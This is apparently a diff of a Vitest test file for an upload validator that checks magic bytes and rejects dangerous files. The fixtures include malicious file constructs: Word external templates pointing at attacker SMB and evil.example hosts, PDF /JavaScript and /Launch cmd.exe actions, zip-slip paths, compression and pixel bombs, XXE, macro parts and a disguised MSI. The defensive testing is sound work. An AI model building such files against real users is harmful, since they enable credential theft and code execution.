@@ -1,10 +1,10 @@
 import { mkdtemp, rm, writeFile } from "node:fs/promises";
 import { tmpdir } from "node:os";
 import path from "node:path";
+import { deflateRawSync } from "node:zlib";
 import { afterAll, beforeAll, describe, expect, it } from "vitest";
 import { sniff, sniffFile, type ByteSource } from "../files/sniff";
 
-/** A ByteSource over an in-memory buffer. */
 function source(bytes: Uint8Array): ByteSource {
   return {
     size: bytes.length,
@@ -12,50 +12,174 @@ function source(bytes: Uint8Array): ByteSource {
   };
 }
 
-/**
- * A minimal ZIP whose central directory lists `names` (the parser reads only
- * the end record and the directory, like any ZIP reader). Options break it.
- */
-function zip(names: string[], opts: { zip64?: boolean; badSignature?: boolean } = {}): Buffer {
-  const local = Buffer.from([0x50, 0x4b, 0x03, 0x04, ...new Array(26).fill(0)]);
-  const entries = names.map((name) => {
-    const n = Buffer.from(name, "utf8");
-    const e = Buffer.alloc(46 + n.length);
-    e.writeUInt32LE(opts.badSignature ? 0x12345678 : 0x02014b50, 0);
-    e.writeUInt16LE(n.length, 28);
-    n.copy(e, 46);
-    return e;
-  });
-  const cd = Buffer.concat(entries);
+interface ZipSpec {
+  name: string;
+  content?: string;
+  deflate?: boolean;
+  compSizeOverride?: number;
+  uncompSizeOverride?: number;
+  extra?: Buffer;
+}
+
+function makeZip(
+  specs: Array<string | ZipSpec>,
+  opts: {
+    zip64?: boolean;
+    zip64Locator?: boolean;
+    badSignature?: boolean;
+    trailingEocdBytes?: Buffer;
+    trailingCdBytes?: Buffer;
+    declaredEntriesOverride?: number;
+    multiDisk?: boolean;
+  } = {},
+): Buffer {
+  const localParts: Buffer[] = [];
+  const cdParts: Buffer[] = [];
+  let offset = 0;
+
+  for (const item of specs) {
+    const spec: ZipSpec = typeof item === "string" ? { name: item } : item;
+    const rawContent = Buffer.from(
+      spec.content ??
+        (spec.name === "[Content_Types].xml"
+          ? '<?xml version="1.0"?><Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types"></Types>'
+          : spec.name.endsWith(".rels")
+            ? '<?xml version="1.0"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"></Relationships>'
+            : "<xml/>"),
+      "utf8",
+    );
+    const useDeflate = spec.deflate ?? false;
+    const compressed = useDeflate ? deflateRawSync(rawContent) : rawContent;
+    const nameBytes = Buffer.from(spec.name, "utf8");
+
+    const lh = Buffer.alloc(30 + nameBytes.length);
+    lh.writeUInt32LE(0x04034b50, 0);
+    lh.writeUInt16LE(useDeflate ? 8 : 0, 8);
+    lh.writeUInt32LE(compressed.length, 18);
+    lh.writeUInt32LE(rawContent.length, 22);
+    lh.writeUInt16LE(nameBytes.length, 26);
+    nameBytes.copy(lh, 30);
+
+    const localOffset = offset;
+    localParts.push(lh, compressed);
+    offset += lh.length + compressed.length;
+
+    const extra = spec.extra ?? Buffer.alloc(0);
+    const cd = Buffer.alloc(46 + nameBytes.length + extra.length);
+    cd.writeUInt32LE(opts.badSignature ? 0x12345678 : 0x02014b50, 0);
+    cd.writeUInt16LE(useDeflate ? 8 : 0, 10);
+    cd.writeUInt32LE(spec.compSizeOverride ?? compressed.length, 20);
+    cd.writeUInt32LE(spec.uncompSizeOverride ?? rawContent.length, 24);
+    cd.writeUInt16LE(nameBytes.length, 28);
+    cd.writeUInt16LE(extra.length, 30);
+    cd.writeUInt32LE(localOffset, 42);
+    nameBytes.copy(cd, 46);
+    if (extra.length > 0) extra.copy(cd, 46 + nameBytes.length);
+    cdParts.push(cd);
+  }
+
+  if (opts.trailingCdBytes) cdParts.push(opts.trailingCdBytes);
+  const cdBuf = Buffer.concat(cdParts);
+
+  const locator = opts.zip64Locator ? Buffer.alloc(20) : Buffer.alloc(0);
+  if (opts.zip64Locator) locator.writeUInt32LE(0x07064b50, 0);
+
   const eocd = Buffer.alloc(22);
   eocd.writeUInt32LE(0x06054b50, 0);
-  eocd.writeUInt16LE(names.length, 8);
-  eocd.writeUInt16LE(names.length, 10);
-  eocd.writeUInt32LE(cd.length, 12);
-  eocd.writeUInt32LE(opts.zip64 ? 0xffffffff : local.length, 16);
-  return Buffer.concat([local, cd, eocd]);
+  if (opts.multiDisk) eocd.writeUInt16LE(1, 4);
+  const count = opts.declaredEntriesOverride ?? specs.length;
+  eocd.writeUInt16LE(count, 8);
+  eocd.writeUInt16LE(count, 10);
+  eocd.writeUInt32LE(cdBuf.length, 12);
+  eocd.writeUInt32LE(opts.zip64 ? 0xffffffff : offset, 16);
+
+  return Buffer.concat([...localParts, cdBuf, locator, eocd, opts.trailingEocdBytes ?? Buffer.alloc(0)]);
+}
+
+function makePng(width: number, height: number): Buffer {
+  const b = Buffer.alloc(29);
+  Buffer.from([0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a]).copy(b, 0);
+  b.writeUInt32BE(13, 8);
+  b.write("IHDR", 12, "ascii");
+  b.writeUInt32BE(width, 16);
+  b.writeUInt32BE(height, 20);
+  return b;
+}
+
+function makeJpeg(width: number, height: number): Buffer {
+  return Buffer.from([
+    0xff, 0xd8,
+    0xff, 0xe0, 0x00, 0x10, 0x4a, 0x46, 0x49, 0x46, 0x00, 0x01, 0x01, 0x00, 0x00, 0x01, 0x00, 0x01, 0x00, 0x00,
+    0xff, 0xc0, 0x00, 0x0b, 0x08, (height >> 8) & 0xff, height & 0xff, (width >> 8) & 0xff, width & 0xff,
+    0x01, 0x01, 0x11, 0x00,
+    0xff, 0xd9,
+  ]);
+}
+
+function makeWebpVp8L(width: number, height: number): Buffer {
+  const b = Buffer.alloc(34);
+  b.write("RIFF", 0, "ascii");
+  b.writeUInt32LE(26, 4);
+  b.write("WEBP", 8, "ascii");
+  b.write("VP8L", 12, "ascii");
+  b.writeUInt32LE(14, 16);
+  b[20] = 0x2f;
+  const bits = ((width - 1) & 0x3fff) | (((height - 1) & 0x3fff) << 14);
+  b.writeUInt32LE(bits >>> 0, 21);
+  return b;
+}
+
+function makeCfb(entries: Array<{ name: string; type: number }>, rootClsid?: number[]): Buffer {
+  const header = Buffer.alloc(512, 0xff);
+  Buffer.from([0xd0, 0xcf, 0x11, 0xe0, 0xa1, 0xb1, 0x1a, 0xe1]).copy(header, 0);
+  header.writeUInt16LE(3, 26); // v3
+  header.writeUInt16LE(9, 30); // 512-byte sectors
+  header.writeUInt32LE(1, 48); // first directory sector = 1
+  header.writeUInt32LE(0, 76); // first FAT sector = 0
+
+  const fat = Buffer.alloc(512, 0xff);
+  fat.writeUInt32LE(0xfffffffd, 0); // FAT sector
+  fat.writeUInt32LE(0xfffffffe, 4); // Dir end of chain
+
+  const dir = Buffer.alloc(512, 0);
+  entries.slice(0, 4).forEach((entry, idx) => {
+    const off = idx * 128;
+    const utf16 = Buffer.from(`${entry.name}\0`, "utf16le");
+    utf16.copy(dir, off, 0, Math.min(utf16.length, 64));
+    dir.writeUInt16LE(Math.min(utf16.length, 64), off + 64);
+    dir[off + 66] = entry.type;
+    if (idx === 0 && rootClsid) {
+      Buffer.from(rootClsid).copy(dir, off + 80);
+    }
+  });
+
+  return Buffer.concat([header, fat, dir]);
 }
 
 const DOCX = ["[Content_Types].xml", "_rels/.rels", "word/document.xml", "docProps/core.xml"];
 const XLSX = ["[Content_Types].xml", "xl/workbook.xml", "xl/worksheets/sheet1.xml"];
 const PPTX = ["[Content_Types].xml", "ppt/presentation.xml"];
 
+const VALID_MSG = makeCfb([
+  { name: "Root Entry", type: 5 },
+  { name: "__properties_version1.0", type: 2 },
+  { name: "__substg1.0_0037001F", type: 2 },
+]);
+
 const bytes = (...values: number[]) => Uint8Array.from(values);
 const text = (value: string) => new TextEncoder().encode(value);
 
 describe("sniff (ADR-0026 §4): magic bytes decide, the extension must agree", () => {
   it.each([
-    ["a.pdf", text("%PDF-1.7\n%..."), "application/pdf"],
-    ["a.png", bytes(0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a, 0), "image/png"],
-    ["a.jpg", bytes(0xff, 0xd8, 0xff, 0xe0, 0), "image/jpeg"],
-    ["a.JPEG", bytes(0xff, 0xd8, 0xff, 0xdb), "image/jpeg"],
-    [
-      "mail.msg",
-      bytes(0xd0, 0xcf, 0x11, 0xe0, 0xa1, 0xb1, 0x1a, 0xe1, 0),
-      "application/vnd.ms-outlook",
-    ],
+    ["a.pdf", text("%PDF-1.7\n%...\n%%EOF\n"), "application/pdf"],
+    ["a.png", makePng(64, 32), "image/png"],
+    ["a.jpg", makeJpeg(100, 100), "image/jpeg"],
+    ["a.JPEG", makeJpeg(16, 16), "image/jpeg"],
+    ["a.gif", text("GIF89a\x10\x00\x10\x00"), "image/gif"],
+    ["a.webp", makeWebpVp8L(32, 32), "image/webp"],
+    ["mail.msg", VALID_MSG, "application/vnd.ms-outlook"],
     ["notes.txt", text("Hello, été\r\nsecond line"), "text/plain; charset=utf-8"],
-    ["data.csv", text("﻿a,b\n1,2\n"), "text/csv; charset=utf-8"],
+    ["data.csv", text("\uFEFFa,b\n1,2\n"), "text/csv; charset=utf-8"],
     ["mail.eml", text("Received: from x\r\nSubject: hi\r\n\r\nbody"), "message/rfc822"],
     ["mail.eml", text("MIME-Version: 1.0\nFrom: a@b.c\n"), "message/rfc822"],
   ])("%s is accepted as %s", async (name, content, type) => {
@@ -67,23 +191,134 @@ describe("sniff (ADR-0026 §4): magic bytes decide, the extension must agree", (
     [".xlsx", XLSX, "spreadsheetml.sheet"],
     [".pptx", PPTX, "presentationml.presentation"],
   ])("an Office %s is recognised by its parts", async (ext, names, type) => {
-    const result = await sniff(source(zip(names)), `file${ext}`);
+    const result = await sniff(source(makeZip(names, { multiDisk: false })), `file${ext}`);
     expect(result.ok && result.contentType.endsWith(type)).toBe(true);
   });
 
+  it("allows harmless https hyperlinks inside .rels while blocking external templates and SMB", async () => {
+    const withHyperlink = makeZip([
+      "[Content_Types].xml",
+      {
+        name: "word/_rels/document.xml.rels",
+        deflate: true,
+        content:
+          '<Relationships><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/hyperlink" Target="https://example.com" TargetMode="External"/></Relationships>',
+      },
+      "word/document.xml",
+    ]);
+    expect((await sniff(source(withHyperlink), "links.docx")).ok).toBe(true);
+
+    const withExternalTemplate = makeZip([
+      "[Content_Types].xml",
+      {
+        name: "word/_rels/settings.xml.rels",
+        deflate: true,
+        content:
+          '<Relationships><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="file://attacker/share/evil.dotm" TargetMode="External"/></Relationships>',
+      },
+      "word/document.xml",
+    ]);
+    expect(await sniff(source(withExternalTemplate), "template.docx")).toEqual({
+      ok: false,
+      reason: "type",
+    });
+
+    const withEncodedExternal = makeZip([
+      "[Content_Types].xml",
+      {
+        name: "word/_rels/settings.xml.rels",
+        content:
+          '<Relationships><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="https://evil.example/x.dotm" TargetMode="&#x45;xternal"/></Relationships>',
+      },
+      "word/document.xml",
+    ]);
+    expect(await sniff(source(withEncodedExternal), "encoded.docx")).toEqual({
+      ok: false,
+      reason: "type",
+    });
+  });
+
   it.each([
-    ["a PDF named .docx", "a.docx", text("%PDF-1.4")],
-    ["a PNG named .jpg", "a.jpg", bytes(0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a)],
-    ["a JPEG named .pdf", "a.pdf", bytes(0xff, 0xd8, 0xff)],
-    ["a Word file named .xlsx", "a.xlsx", zip(DOCX)],
-    ["a plain ZIP named .docx", "a.docx", zip(["readme.txt", "src/main.c"])],
-    ["a ZIP without [Content_Types].xml", "a.docx", zip(["word/document.xml"])],
-    ["an Office file with macros", "a.docx", zip([...DOCX, "word/vbaProject.bin"])],
-    ["a ZIP mixing Word and Excel parts", "a.docx", zip([...DOCX, "xl/workbook.xml"])],
-    ["a Zip64 archive", "a.docx", zip(DOCX, { zip64: true })],
-    ["a damaged central directory", "a.docx", zip(DOCX, { badSignature: true })],
-    ["a ZIP named .zip", "a.zip", zip(DOCX)],
-    ["an OLE file named .doc", "old.doc", bytes(0xd0, 0xcf, 0x11, 0xe0, 0xa1, 0xb1, 0x1a, 0xe1)],
+    ["a PDF named .docx", "a.docx", text("%PDF-1.4\n%%EOF")],
+    ["a PDF missing %%EOF", "a.pdf", text("%PDF-1.7\nno trailer")],
+    ["a PDF with /JavaScript", "a.pdf", text("%PDF-1.7\n1 0 obj<</JavaScript (alert(1))>>\n%%EOF")],
+    ["a PDF with /Launch", "a.pdf", text("%PDF-1.7\n/Launch /F (cmd.exe)\n%%EOF")],
+    ["a PNG pixel bomb (9000x9000)", "bomb.png", makePng(9000, 9000)],
+    ["a PNG 0-width", "zero.png", makePng(0, 10)],
+    ["a JPEG pixel bomb", "bomb.jpg", makeJpeg(8000, 5000)],
+    ["a GIF pixel bomb", "bomb.gif", Buffer.from("GIF89a\x00\x20\x00\x20")],
+    ["a WebP pixel bomb", "bomb.webp", makeWebpVp8L(8193, 8193)],
+    ["a PNG named .jpg", "a.jpg", makePng(10, 10)],
+    ["a JPEG named .pdf", "a.pdf", makeJpeg(10, 10)],
+    ["a Word file named .xlsx", "a.xlsx", makeZip(DOCX)],
+    ["a plain ZIP named .docx", "a.docx", makeZip(["readme.txt", "src/main.c"])],
+    ["a ZIP without [Content_Types].xml", "a.docx", makeZip(["word/document.xml"])],
+    ["an Office file with macros", "a.docx", makeZip([...DOCX, "word/vbaProject.bin"])],
+    ["a Windows-backslash macro entry", "a.docx", makeZip([...DOCX, "word\\vbaProject.bin"])],
+    ["an ActiveX OOXML entry", "a.xlsx", makeZip([...XLSX, "xl/activeX/activeX1.xml"])],
+    ["an Excel 4.0 macrosheet", "a.xlsx", makeZip([...XLSX, "xl/macrosheets/sheet1.xml"])],
+    [
+      "a Content_Types macroEnabled override",
+      "a.docx",
+      makeZip([
+        {
+          name: "[Content_Types].xml",
+          content: '<Types><Override ContentType="application/vnd.ms-word.document.macroEnabled.main+xml"/></Types>',
+        },
+        "word/document.xml",
+      ]),
+    ],
+    [
+      "an XXE DOCTYPE inside Content_Types",
+      "a.docx",
+      makeZip([
+        { name: "[Content_Types].xml", content: '<!DOCTYPE x [<!ENTITY a "b">]><Types/>' },
+        "word/document.xml",
+      ]),
+    ],
+    [
+      "an OOXML compression bomb",
+      "a.docx",
+      makeZip([
+        "[Content_Types].xml",
+        { name: "word/document.xml", compSizeOverride: 100, uncompSizeOverride: 50 * 1024 * 1024 },
+      ]),
+    ],
+    ["duplicate entries in OOXML", "a.docx", makeZip([...DOCX, "word/document.xml"])],
+    ["zip-slip traversal in OOXML", "a.docx", makeZip([...DOCX, "word/../../evil.xml"])],
+    ["trailing CD entries past declared count", "a.docx", makeZip(DOCX, { declaredEntriesOverride: 3 })],
+    ["a Zip64 archive", "a.docx", makeZip(DOCX, { zip64: true })],
+    ["a Zip64 locator", "a.docx", makeZip(DOCX, { zip64Locator: true })],
+    ["a multi-disk ZIP", "a.docx", makeZip(DOCX, { multiDisk: true })],
+    ["trailing bytes after EOCD", "a.docx", makeZip(DOCX, { trailingEocdBytes: Buffer.from("polyglot") })],
+    ["a damaged central directory", "a.docx", makeZip(DOCX, { badSignature: true })],
+    ["a ZIP named .zip", "a.zip", makeZip(DOCX)],
+    ["an OLE file named .doc", "old.doc", VALID_MSG],
+    [
+      "an MSI disguised as .msg",
+      "installer.msg",
+      makeCfb(
+        [
+          { name: "Root Entry", type: 5 },
+          { name: "__properties_version1.0", type: 2 },
+        ],
+        [0x84, 0x10, 0x0c, 0x00, 0x00, 0x00, 0x00, 0x00, 0xc0, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x46],
+      ),
+    ],
+    [
+      "a macro .doc disguised as .msg",
+      "macro.msg",
+      makeCfb([
+        { name: "Root Entry", type: 5 },
+        { name: "WordDocument", type: 2 },
+        { name: "__properties_version1.0", type: 2 },
+      ]),
+    ],
+    [
+      "a bare CFBF without MAPI entries",
+      "empty.msg",
+      makeCfb([{ name: "Root Entry", type: 5 }, { name: "RandomStream", type: 2 }]),
+    ],
     ["an executable named .txt", "a.txt", text("MZ\u0090\u0000\u0003")],
     ["text with a NUL byte", "a.txt", bytes(0x61, 0x00, 0x62)],
     ["invalid UTF-8", "a.csv", bytes(0x61, 0xff, 0xfe, 0x62)],
@@ -96,13 +331,67 @@ describe("sniff (ADR-0026 §4): magic bytes decide, the extension must agree", (
     expect(await sniff(source(content), name)).toEqual({ ok: false, reason: "type" });
   });
 
+  it("refuses Info-ZIP 0x7075 Unicode extra field mismatches", async () => {
+    const mismatchExtra = Buffer.alloc(9 + 10);
+    mismatchExtra.writeUInt16LE(0x7075, 0);
+    mismatchExtra.writeUInt16LE(5 + 10, 2);
+    mismatchExtra[4] = 1;
+    mismatchExtra.writeUInt32LE(0x12345678, 5);
+    mismatchExtra.write("evil.xml\0\0", 9, "utf8");
+    const badZip = makeZip([
+      "[Content_Types].xml",
+      { name: "word/document.xml", extra: mismatchExtra },
+    ]);
+    expect(await sniff(source(badZip), "a.docx")).toEqual({ ok: false, reason: "type" });
+  });
+
+  it("refuses OOXML .rels external templates disguised with XML namespace prefixes or > inside attributes", async () => {
+    const namespaced = makeZip([
+      "[Content_Types].xml",
+      "word/document.xml",
+      {
+        name: "word/_rels/settings.xml.rels",
+        content:
+          '<r:Relationships xmlns:r="http://schemas.openxmlformats.org/package/2006/relationships">' +
+          '<r:Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" ' +
+          'Target="\\\\attacker\\share\\evil.dotm" TargetMode="External"/>' +
+          "</r:Relationships>",
+      },
+    ]);
+    expect(await sniff(source(namespaced), "ns.docx")).toEqual({ ok: false, reason: "type" });
+
+    const quotedGt = makeZip([
+      "[Content_Types].xml",
+      "word/document.xml",
+      {
+        name: "word/_rels/settings.xml.rels",
+        content:
+          '<Relationships><Relationship Id="a>b" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" ' +
+          'Target="\\\\attacker\\share\\evil.dotm" TargetMode="External"/></Relationships>',
+      },
+    ]);
+    expect(await sniff(source(quotedGt), "gt.docx")).toEqual({ ok: false, reason: "type" });
+
+    const spoofedType = makeZip([
+      "[Content_Types].xml",
+      "word/document.xml",
+      {
+        name: "word/_rels/document.xml.rels",
+        content:
+          '<Relationships><Relationship Id="rId1" Type="https://evil.example/hyperlink" ' +
+          'Target="https://example.com" TargetMode="External"/></Relationships>',
+      },
+    ]);
+    expect(await sniff(source(spoofedType), "spoof.docx")).toEqual({ ok: false, reason: "type" });
+  });
+
   it("refuses an empty file", async () => {
     expect(await sniff(source(new Uint8Array(0)), "a.pdf")).toEqual({ ok: false, reason: "empty" });
   });
 
   it("checks UTF-8 across chunk boundaries and the whole file", async () => {
     const big = Buffer.alloc(200 * 1024, "a");
-    big.write("é", 64 * 1024 - 1, "utf8"); // a two-byte character split over the first boundary
+    big.write("é", 64 * 1024 - 1, "utf8");
     expect((await sniff(source(big), "big.txt")).ok).toBe(true);
     big[150 * 1024] = 0;
     expect((await sniff(source(big), "big.txt")).ok).toBe(false);
@@ -125,7 +414,7 @@ describe("sniffFile reads the file on disk", () => {
 
   it("sniffs a stored temp file", async () => {
     const file = path.join(dir, "upload");
-    await writeFile(file, zip(XLSX));
+    await writeFile(file, makeZip(XLSX));
     const result = await sniffFile(file, "Budget.xlsx");
     expect(result.ok).toBe(true);
   });
